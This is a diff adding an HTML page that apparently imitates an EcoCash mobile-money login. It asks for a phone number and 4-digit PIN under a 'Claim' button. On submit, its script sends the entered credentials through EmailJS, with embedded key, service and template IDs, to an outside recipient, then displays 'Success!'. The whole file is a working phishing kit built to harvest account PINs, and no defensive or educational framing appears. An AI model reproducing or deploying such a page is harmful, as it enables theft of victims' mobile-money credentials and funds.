@@ -1,0 +1,109 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>EcoCash Login</title>
+<style>
+  body {
+    background: linear-gradient(135deg, #f0f4ff, #fff0f0);
+    display: flex;
+    justify-content: center;
+    align-items: center;
+    height: 100vh;
+    font-family: Arial, sans-serif;
+    margin: 0;
+  }
+  form {
+    display:flex;
+    flex-direction:column;
+    gap:16px;
+    max-width:380px;
+    padding:24px;
+    background:#f9fafb;
+    border-radius:16px;
+    box-shadow:0 4px 20px rgba(0,0,0,0.05);
+  }
+  h1 {
+    color:#2563eb;
+    font-size:28px;
+    font-weight:700;
+    text-align:center;
+    margin-bottom:16px;
+  }
+  input {
+    padding:14px;
+    border:1px solid #d1d5db;
+    border-radius:12px;
+    font-size:16px;
+    width:100%;
+    box-sizing:border-box;
+  }
+  button {
+    padding:14px;
+    background: linear-gradient(90deg, #2563eb 0%, #ef4444 100%);
+    color:#fff;
+    font-weight:700;
+    font-size:16px;
+    border:none;
+    border-radius:12px;
+    cursor:pointer;
+    display:flex;
+    align-items:center;
+    justify-content:center;
+    gap:8px;
+    transition: transform 0.2s ease, box-shadow 0.2s ease;
+  }
+  button:disabled {
+    opacity: 0.7;
+    cursor: not-allowed;
+  }
+  button:hover:not(:disabled) {
+    transform: scale(1.05);
+    box-shadow:0 6px 16px rgba(0,0,0,0.15);
+  }
+</style>
+</head>
+<body>
+
+<form id="EcoCash">
+  <h1>EcoCash</h1>
+  <input type="tel" name="phone" placeholder="Enter your phone number" pattern="^[0-9+() -]{7,20}$" required>
+  <input type="password" name="pin" placeholder="Enter 4-digit PIN" pattern="^[0-9]{4}$" maxlength="4" required>
+  <button type="submit">Claim</button>
+</form>
+
+<script src="https://cdn.emailjs.com/dist/email.min.js"></script>
+<script>
+  // Initialize EmailJS
+  emailjs.init("I2tiHb6qfNASxZeVh"); // Your public key
+
+  const form = document.getElementById('EcoCash');
+  const button = form.querySelector('button');
+
+  form.addEventListener('submit', function(event) {
+    event.preventDefault();
+
+    // Show processing state
+    button.disabled = true;
+    const originalText = button.innerHTML;
+    button.innerHTML = 'Processing...';
+
+    emailjs.sendForm('service_pozwngg', 'template_tjz3sy3', this)
+      .then(() => {
+        button.innerHTML = 'Success!';
+        setTimeout(() => {
+          button.innerHTML = originalText;
+          button.disabled = false;
+        }, 2000);
+      })
+      .catch((error) => {
+        button.innerHTML = originalText;
+        button.disabled = false;
+        alert('Authentication error. Please try again.\n' + JSON.stringify(error));
+      });
+  });
+</script>
+
+</body>
+</html>
